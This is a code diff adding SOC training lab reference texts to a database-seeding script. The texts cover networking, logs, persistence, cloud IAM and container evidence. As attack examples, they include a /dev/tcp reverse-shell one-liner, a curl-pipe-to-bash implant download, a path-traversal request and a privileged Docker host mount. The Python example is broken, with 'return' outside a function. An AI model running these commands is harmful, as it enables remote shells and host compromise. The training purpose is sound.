@@ -5719,6 +5719,504 @@ const labs = [
   {"slug": "s3-d1-l7-soc-tool-ecosystem", "title": "SOC Tool Ecosystem — SIEM, EDR, NDR, SOAR: Right Tool for the Right Alert", "lab_id": "S3-D1-L2", "session_tag": null, "description": "Given a detection scenario, identify which SOC tool (SIEM, EDR, NDR, SOAR, UEBA) provides the primary evidence or response capability. Understand tool boundaries, data sources, and how they chain together in a real SOC workflow.", "difficulty": "beginner", "category": "SOC Operations", "points": 100, "alert_refs": "[]", "order_index": 138, "is_visible": 1, "evidence_files": [], "tools": []}
 ];
 
+const labReferenceMaterials = [
+  {
+    slug: "s2-d1-l3-ip-addressing",
+    reference: `S2-D1-L3 Reference — IP Addressing and NAT
+
+RFC1918 private ranges:
+- 10.0.0.0/8
+- 172.16.0.0/12
+- 192.168.0.0/16
+
+Worked example:
+- IP: 192.168.10.50/26
+- /26 block size: 64 addresses
+- Network block containing .50: 192.168.10.0 - 192.168.10.63
+- Network address: 192.168.10.0
+- Broadcast address: 192.168.10.63
+
+SOC NAT context:
+- Internal source before NAT: 172.16.5.20
+- Public source after NAT: 198.51.100.10
+- External destinations see the translated public IP, not the internal RFC1918 address.`
+  },
+  {
+    slug: "s2-d1-l4-port-protocol-speed-round",
+    reference: `S2-D1-L4 Reference — High-Value SOC Ports
+
+Common ports:
+- 22/TCP SSH
+- 25/TCP SMTP
+- 53/TCP/UDP DNS
+- 80/TCP HTTP
+- 443/TCP HTTPS
+- 445/TCP SMB
+- 3389/TCP RDP
+- 4444/TCP common reverse shell / Metasploit listener
+
+Triage reminders:
+- External 3389/RDP and 445/SMB exposure is high risk.
+- Workstations sending DNS directly to unauthorized external resolvers can indicate tunneling or C2.
+- Outbound 4444 to the internet is a strong reverse shell indicator.`
+  },
+  {
+    slug: "s2-d1-l6-http-request-analysis",
+    reference: `S2-D1-L6 Reference — Apache access.log Excerpts
+
+203.0.113.42 - - [15/Mar/2024:09:14:44] "GET /../../../../etc/passwd HTTP/1.1" 500 0
+192.168.1.50 - - [15/Mar/2024:09:14:25] "POST /login.php HTTP/1.1" 302 0
+203.0.113.42 - - [15/Mar/2024:09:15:10] "OPTIONS * HTTP/1.1" 200 142
+192.168.1.50 - - [15/Mar/2024:09:16:02] "GET /dashboard HTTP/1.1" 200 5412
+
+Analyst notes:
+- ../../../../etc/passwd is path traversal.
+- HTTP 302 after POST /login.php usually means redirect after successful login.
+- OPTIONS * can enumerate allowed methods.
+- HTTP 200 with unusually large response bodies can indicate unexpected data disclosure.`
+  },
+  {
+    slug: "s2-d1-l7-firewall-rule-analysis",
+    reference: `S2-D1-L7 Reference — Firewall Ruleset
+
+Rules:
+1. ACCEPT tcp -- any any dport 443
+2. DROP tcp -- any any dport 3389
+3. ACCEPT tcp -- 10.0.0.0/8 any dport 22
+4. ACCEPT all -- any any state ESTABLISHED,RELATED
+5. DROP all -- any any
+
+Connection attempts:
+- 203.0.113.42 -> internal-server:443
+- 198.51.100.5 -> internal-server:3389
+- 185.220.101.47 -> internal-server:22
+- 10.0.0.45 -> internal-server:22
+- workstation -> 185.220.101.47:4444 outbound
+
+Default deny blocks traffic that is not explicitly permitted. ESTABLISHED,RELATED covers return traffic, not the original outbound connection.`
+  },
+  {
+    slug: "s2-d1-l10-network-attack-types",
+    reference: `S2-D1-L8 Reference — Network Attack Evidence
+
+Port scan:
+Suricata: ET SCAN Nmap Scripting Engine User-Agent Detected
+Zeek conn.log: src=192.168.1.50 dst=10.0.0.5 ports=1-65534 attempts=65534 duration=11s state=REJ
+
+ARP poisoning:
+Actual gateway 10.0.0.1 MAC 00:11:22:33:44:55
+Suspicious claim: 00:50:56:AB:CD:EF claims 10.0.0.1
+
+SYN flood:
+10.0.0.80 receives 800000 SYN packets/sec from 45000 sources. SYN-ACK sent, ACK never arrives.
+
+DNS spoofing:
+Legitimate DNS answer payroll.internal.corp -> 10.1.1.50
+Rogue answer from 10.10.99.5 -> 10.99.99.99
+
+Lateral movement:
+10.5.5.10 completes TCP handshake to CFO workstation and reads SMB shares.`
+  },
+  {
+    slug: "s2-d2-l1-windows-architecture",
+    reference: `S2-D2-L1 Reference — Windows Process Baseline
+
+Known-good expectations:
+- svchost.exe path: C:\\Windows\\System32\\svchost.exe
+- lsass.exe parent: wininit.exe
+- csrss.exe: one per Windows session
+- System process: PID 4, no normal parent
+- Kernel: Ring 0 / kernel mode
+
+Suspicious examples:
+- C:\\Users\\john\\AppData\\Roaming\\svchost.exe
+- lsass.exe with ParentImage=explorer.exe
+- System-looking binaries outside System32 or signed vendor paths`
+  },
+  {
+    slug: "s2-d2-l6-autoruns-persistence",
+    reference: `S2-D2-L7 Reference — Autoruns Snapshot Diff
+
+Clean baseline:
+- No HKCU Run entry named WindowsUpdate
+- No scheduled task running from C:\\Temp
+
+Post-attack additions:
+- HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsUpdate -> C:\\Temp\\beacon.exe
+- Scheduled Task: WindowsUpdateCheck
+  - Command: C:\\Temp\\beacon.exe
+  - Run as: NT AUTHORITY\\SYSTEM
+  - Trigger: every 15 minutes
+
+Investigation pivots:
+- Sysmon Event ID 1 for first execution
+- Sysmon Event ID 3 for network connections
+- Check other hosts contacted by beacon.exe`
+  },
+  {
+    slug: "s2-d3-l9-linux-vs-windows-artefacts",
+    reference: `S2-D3-L1 Reference — Linux and Windows Artefact Comparison
+
+Linux persistence:
+- /etc/crontab
+- /etc/cron.d/
+- per-user crontabs via crontab -u USER -l
+- Suspicious entry: * * * * * root /tmp/.update.sh
+
+Linux auth log:
+Mar 15 03:22:14 webserver01 sshd[2341]: Failed password for root from 185.220.101.47 port 44821 ssh2
+
+Windows failed logon:
+EventID 4625, Account Name: Administrator, Source IP: 185.220.101.47
+
+Web shell patterns:
+- IIS upload.aspx -> cmd.exe /c whoami
+- nginx -> bash -i >& /dev/tcp/185.220.101.47/4444 0>&1
+
+Anti-forensics:
+- Linux: cleared bash_history or truncated /var/log/auth.log
+- Windows: EventID 1102 or 104 records log clearing`
+  },
+  {
+    slug: "s2-d3-l1-linux-filesystem-forensics",
+    reference: `S2-D3-L2 Reference — Linux Filesystem Snapshot
+
+Suspicious /tmp listing:
+- /tmp/.update.sh mode=755 owner=www-data mtime=2024-03-15 09:16
+- /tmp/.cache/.x pid helper mode=755 owner=www-data
+- /var/www/html/uploads/shell.php owner=www-data
+
+Command pivots:
+- find /tmp -type f -perm -111 -ls
+- find / -mtime -1 -type f 2>/dev/null
+- grep -R "185.220.101.47" /tmp /var/www /etc/cron* 2>/dev/null
+
+Key idea: executable files in /tmp, hidden dotfiles, and web-writable upload paths are high-signal during Linux web-server IR.`
+  },
+  {
+    slug: "s2-d3-l4-b-linux-log-anatomy",
+    reference: `S2-D3-L5 Reference — Linux Log Anatomy
+
+auth.log:
+Mar 15 09:14:21 web01 sshd[1842]: Failed password for root from 185.220.101.47 port 53001 ssh2
+
+syslog:
+Mar 15 09:15:04 web01 CRON[1902]: (www-data) CMD (/tmp/.update.sh)
+
+nginx access.log:
+185.220.101.47 - - [15/Mar/2024:09:15:10 +0000] "POST /upload.php HTTP/1.1" 200 143 "-" "curl/8.0"
+
+auditd:
+type=EXECVE msg=audit(1710494164.123:88): argc=3 a0="bash" a1="-c" a2="/tmp/.update.sh"
+
+Field reminders:
+- syslog timestamp has no year.
+- process[pid] identifies the service and PID.
+- source IP, username, command, and path are the key extraction targets.`
+  },
+  {
+    slug: "s2-d3-l5-linux-command-challenge",
+    reference: `S2-D3-L7 Reference — Analyst Command Pipelines
+
+Sample auth.log lines:
+Mar 15 09:01:11 web01 sshd[1001]: Failed password for root from 185.220.101.47 port 50111 ssh2
+Mar 15 09:01:12 web01 sshd[1002]: Failed password for admin from 185.220.101.47 port 50112 ssh2
+Mar 15 09:02:30 web01 sshd[1022]: Accepted password for root from 10.0.0.8 port 49900 ssh2
+
+Pipeline patterns:
+- grep 'Failed password' auth.log
+- awk '{print $11}' extracts source IP in the failed-password format.
+- sort | uniq -c | sort -rn counts and ranks values.
+- grep 'Accepted password for root' auth.log | awk '{print $1, $2, $3}' extracts successful login timestamps.
+- comm -12 fileA fileB finds intersection between two sorted files.`
+  },
+  {
+    slug: "s2-d4-l1-aws-service-identification",
+    reference: `S2-D4-L1 Reference — CloudTrail eventSource Map
+
+Common CloudTrail eventSource values:
+- s3.amazonaws.com -> Amazon S3 object/bucket activity
+- iam.amazonaws.com -> IAM users, roles, policies, access keys
+- ec2.amazonaws.com -> EC2 instances, security groups, snapshots
+- sts.amazonaws.com -> AssumeRole and temporary credentials
+- cloudtrail.amazonaws.com -> audit trail configuration
+
+Example event:
+{"eventSource":"iam.amazonaws.com","eventName":"AttachUserPolicy","userIdentity":{"userName":"temp-admin"},"sourceIPAddress":"203.0.113.42"}`
+  },
+  {
+    slug: "s2-d4-l2-iam-policy-review",
+    reference: `S2-D4-L2 Reference — IAM Policy Review
+
+Risky policy pattern:
+{
+  "Effect": "Allow",
+  "Action": "*",
+  "Resource": "*"
+}
+
+Safer policy pattern:
+{
+  "Effect": "Allow",
+  "Action": ["s3:GetObject", "s3:ListBucket"],
+  "Resource": ["arn:aws:s3:::training-bucket", "arn:aws:s3:::training-bucket/*"]
+}
+
+Review checklist:
+- Avoid wildcard Action and Resource unless explicitly justified.
+- Prefer least privilege.
+- Watch for iam:PassRole, sts:AssumeRole, AdministratorAccess, and broad S3 write/delete permissions.`
+  },
+  {
+    slug: "s2-d4-l8-virtualisation-security",
+    reference: `S2-D4-L6 Reference — Virtualisation Security
+
+Key terms:
+- Type 1 hypervisor: runs directly on hardware, e.g. VMware ESXi, Hyper-V, KVM.
+- Type 2 hypervisor: runs inside a host OS, e.g. VirtualBox or VMware Workstation.
+- VMDK: virtual disk file containing the VM operating system, application data, and secrets stored on disk.
+- VMEM: virtual memory snapshot file.
+
+Risk scenarios:
+- Reading VMDK files can expose full offline copies of VMs.
+- VLANs separate network traffic but do not isolate shared hypervisor CPU, memory, or storage resources.
+- ESXiArgs-style attacks encrypt VMDK/VMEM files at the datastore level, bypassing tools inside guest VMs.`
+  },
+  {
+    slug: "s2-d4-l9-container-security",
+    reference: `S2-D4-L7 Reference — Container Runtime Evidence
+
+Dangerous Docker command:
+docker run --privileged -v /:/host nginx:latest
+
+Impact:
+- --privileged removes most container restrictions.
+- -v /:/host mounts the host root filesystem inside the container.
+- An attacker can read /host/etc/shadow, SSH keys, kubeconfig, and modify host startup files.
+
+Falco-style alert:
+Container redis:latest spawned unexpected shell: redis-server -> bash -> curl http://185.220.101.47/implant.sh | bash
+
+Kubernetes risk:
+Service account app-backend-sa has cluster-admin. A compromised pod can read mounted token at /var/run/secrets/kubernetes.io/serviceaccount/token and control the cluster.`
+  },
+  {
+    slug: "s2-d5-l1-python-script-reading",
+    reference: `S2-D5-L1 Reference — Python IOC Extraction Script
+
+import re
+from collections import Counter
+
+pattern = re.compile(r'Failed password.*from (\\d+\\.\\d+\\.\\d+\\.\\d+)')
+counts = Counter()
+total = 0
+
+try:
+    with open('/var/log/auth.log') as f:
+        for line in f:
+            match = pattern.search(line)
+            if match:
+                total += 1
+                counts[match.group(1)] += 1
+except FileNotFoundError:
+    print('auth.log not found')
+    return
+
+print('Total failed attempts:', total)
+print('Unique source IPs:', len(counts))
+for ip, count in counts.most_common(5):
+    if count > 5:
+        print(ip, count)`
+  },
+  {
+    slug: "s2-d5-l2-bash-pipeline-builder",
+    reference: `S2-D5-L2 Reference — Bash Pipeline Building Blocks
+
+Sample tasks:
+- Most frequent attacking IP:
+  grep 'Failed password' auth.log | awk '{print $11}' | sort | uniq -c | sort -rn | head -1 | awk '{print $2}'
+- Count failed SSH logins on Mar 15:
+  grep 'Mar 15' auth.log | grep 'Failed password' | wc -l
+- Timestamps of successful root logins:
+  grep 'Accepted password for root' auth.log | awk '{print $1, $2, $3}'
+- Accounts targeted in failed SSH:
+  grep 'Failed password' auth.log | awk '{print $9}' | sort | uniq -c | sort -rn
+- IPs in both auth and apache logs:
+  comm -12 sorted_auth_ips sorted_apache_ips`
+  },
+  {
+    slug: "s2-d5-l3-log-format-recognition",
+    reference: `S2-D5-L3 Reference — Log Format Examples
+
+Syslog:
+Mar 15 14:22:01 SOC-SIEM sshd[1847]: Failed password for root from 185.220.101.47 port 53001 ssh2
+
+Windows Event XML:
+<Event><System><EventID>4625</EventID><TimeCreated SystemTime="2024-03-15T14:22:01"/><Computer>WIN-VICTIM</Computer></System></Event>
+
+Wazuh JSON:
+{"timestamp":"2024-03-15T14:22:01.331Z","rule":{"level":10,"description":"SSH brute force"},"data":{"srcip":"185.220.101.47"}}
+
+CEF:
+CEF:0|Wazuh|Wazuh|4.7|5763|SSH brute force|10|src=185.220.101.47 dst=10.0.0.5
+
+CSV:
+2024-03-15,14:22:01,203.0.113.42,10.0.0.5,TCP,DROP,3389`
+  },
+  {
+    slug: "s3-d1-l7-soc-tool-ecosystem",
+    reference: `S3-D1-L2 Reference — SOC Tool Selection
+
+Primary tool cues:
+- SIEM: correlation across logs, DNS telemetry, authentication, cloud events, dashboards.
+- EDR: endpoint process trees, memory/API behavior, isolation, file/process telemetry.
+- NDR: network flows, DNS, east-west traffic, packet-derived evidence.
+- SOAR: repeatable enrichment, mailbox search/delete, ticketing, EDR/API actions.
+- UEBA: impossible travel, behavior baselines, abnormal file access and identity activity.
+
+Scenario reminders:
+- DGA DNS patterns need SIEM/NDR DNS visibility.
+- 600 repetitive alerts/hour needs SOAR automation, not disabled detection.
+- Process injection into lsass.exe is EDR-grade endpoint evidence.
+- Phishing response across M365, proxy, SIEM, and EDR is SOAR orchestration.
+- Impossible travel plus abnormal SharePoint access is UEBA/behavior analytics.`
+  },
+  {
+    slug: "yara-rules",
+    reference: `S3-D5-L11 Reference — YARA Basics
+
+YARA stands for Yet Another Recursive Acronym.
+
+Rule structure:
+rule SuspiciousPowerShell {
+  strings:
+    $a = "powershell" nocase
+    $b = "DownloadString" nocase
+  condition:
+    all of them
+}
+
+Condition reminders:
+- all of them = every defined string must match.
+- 2 of them = at least two defined strings must match.
+- nocase = case-insensitive matching.
+
+Common integrations: Wazuh, ClamAV, VirusTotal, EDR platforms, malware sandboxes, and SIEM pipelines.`
+  },
+  {
+    slug: "s2-d1-l1-network-concepts",
+    reference: `S2-D1-L2 Reference — TCP/IP Layers and SOC Traffic
+
+Layer cues:
+- Application: HTTP, DNS, TLS, SMTP, and SIEM-visible application fields.
+- Transport: TCP/UDP ports, sessions, SYN/ACK flags, resets, and scans.
+- Internet: source IP, destination IP, routing, subnets, and public/private ranges.
+- Network Access: Ethernet, MAC addresses, local link framing, and Wi-Fi.
+
+SOC examples:
+- A Suricata alert for repeated SYN packets to many ports is transport-layer behavior.
+- Source and destination IP addresses are internet-layer fields.
+- Port 443, TCP session state, and UDP/53 are transport-layer fields.
+- LAN/east-west means host-to-host traffic inside the environment.
+- WAN/north-south means traffic entering or leaving the environment.`
+  },
+  {
+    slug: "s2-d2-l7-netstat-analysis",
+    reference: `S2-D2-L8 Reference — Netstat Analyst View
+
+Sample netstat -ano output:
+Proto  Local Address        Foreign Address          State        PID
+TCP    10.10.5.23:49722     185.220.101.47:4444     ESTABLISHED  3412
+TCP    0.0.0.0:445          0.0.0.0:0               LISTENING     4
+TCP    10.10.5.23:49780     20.42.65.89:443         ESTABLISHED  1288
+
+PID pivot:
+tasklist /FI "PID eq 3412"
+
+Analyst notes:
+- ESTABLISHED means the connection is currently active.
+- 185.220.101.47:4444 is the suspicious remote endpoint.
+- PID 3412 should be mapped to a process before containment.
+- 0.0.0.0:445 LISTENING PID 4 is normal Windows SMB listening on the system process.
+- Document the socket and process, then isolate or block if the process is confirmed malicious.`
+  },
+  {
+    slug: "s2-d2-l8-powershell-analyst-challenge",
+    reference: `S2-D2-L9 Reference — PowerShell Process Triage
+
+Process inventory:
+Name        Id    CPU   Path
+svchost     712   0.4   C:\\Windows\\System32\\svchost.exe
+svch0st     3412  87.0  C:\\Users\\Bob\\AppData\\Roaming\\svch0st.exe
+powershell  3884  3.1   C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe
+
+Parent process detail:
+ProcessId: 3412
+Name: svch0st.exe
+ParentImageFileName: C:\\Windows\\explorer.exe
+CommandLine: C:\\Users\\Bob\\AppData\\Roaming\\svch0st.exe -WindowStyle Hidden
+
+Useful command:
+Get-CimInstance Win32_Process -Filter "ProcessId=3412"
+
+Analyst notes:
+- Legitimate svchost.exe normally runs from C:\\Windows\\System32.
+- The suspicious process uses a zero in svch0st and runs from a user roaming profile.
+- High CPU plus a user-writable path increases suspicion.
+- explorer.exe as parent suggests user-session execution rather than a normal service launch.`
+  },
+  {
+    slug: "s2-d4-l3-cloudtrail-json-anatomy",
+    reference: `S2-D4-L3 Reference — CloudTrail JSON Anatomy
+
+Sample event:
+{
+  "eventVersion": "1.08",
+  "userIdentity": {
+    "type": "IAMUser",
+    "userName": "devops-user",
+    "arn": "arn:aws:iam::123456789012:user/devops-user"
+  },
+  "eventTime": "2024-03-15T09:16:04Z",
+  "eventSource": "iam.amazonaws.com",
+  "eventName": "CreateUser",
+  "awsRegion": "us-east-1",
+  "sourceIPAddress": "203.0.113.42",
+  "requestParameters": {
+    "userName": "corp-svc-backup2"
+  },
+  "responseElements": {
+    "user": {
+      "userName": "corp-svc-backup2"
+    }
+  }
+}
+
+Field guide:
+- eventName tells you the API action: CreateUser.
+- userIdentity.userName is the actor: devops-user.
+- requestParameters.userName is the new IAM user: corp-svc-backup2.
+- sourceIPAddress is the origin IP: 203.0.113.42.
+- No errorCode means the API call succeeded.`
+  },
+  {
+    slug: "s2-d1-l9-what-is-a-network",
+    reference: `S2-D1-L1 Reference — Network Flow Context
+
+Flow examples:
+- 10.0.0.45 -> 192.168.50.100 over TCP/445 is east-west internal SMB traffic.
+- 10.0.0.45 -> 91.92.128.45 over TCP/443 is north-south outbound internet traffic.
+- 172.16.8.45 -> 216.58.205.78 every 60 seconds with 1.2 KB transferred is beacon-like behavior.
+- 10.10.5.22 -> 10.0.0.5:445 after a credential alert is possible lateral movement.
+- 4,200 internal hosts connecting to 185.220.101.47:80 indicates widespread callback or sinkhole traffic.
+
+NAT reminder:
+- Pre-NAT source: 10.10.1.50
+- Post-NAT public source: 203.0.113.1
+- For host attribution, analysts need the pre-NAT/internal address when available.`
+  }
+];
+
 db.prepare(`CREATE TABLE IF NOT EXISTS labs (
   id INTEGER PRIMARY KEY AUTOINCREMENT,
   slug TEXT UNIQUE NOT NULL,
@@ -5747,11 +6245,13 @@ try { db.prepare('ALTER TABLE labs ADD COLUMN session_tag TEXT').run(); } catch(
 try { db.prepare('ALTER TABLE labs ADD COLUMN tags TEXT DEFAULT "[]"').run(); } catch(e) {}
 try { db.prepare('ALTER TABLE labs ADD COLUMN is_exam INTEGER DEFAULT 0').run(); } catch(e) {}
 
+const labReferenceMaterialBySlug = new Map(labReferenceMaterials.map(item => [item.slug, item.reference]));
 const insertLab = db.prepare(`
   INSERT OR REPLACE INTO labs (slug,title,lab_id,session_tag,description,difficulty,category,points,alert_refs,order_index,is_visible,evidence,reference,evidence_files,tools,is_exam)
   VALUES (?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?)`);
 applyCurriculumMetadataToLabs(labs);
 for (const l of labs) {
+  if (!l.reference && labReferenceMaterialBySlug.has(l.slug)) l.reference = labReferenceMaterialBySlug.get(l.slug);
   const ef = l.evidence_files ? JSON.stringify(l.evidence_files) : null;
   const tl = l.tools ? JSON.stringify(l.tools) : null;
   insertLab.run(l.slug, l.title, l.lab_id || null, l.session_tag || null, l.description, l.difficulty, l.category, l.points,
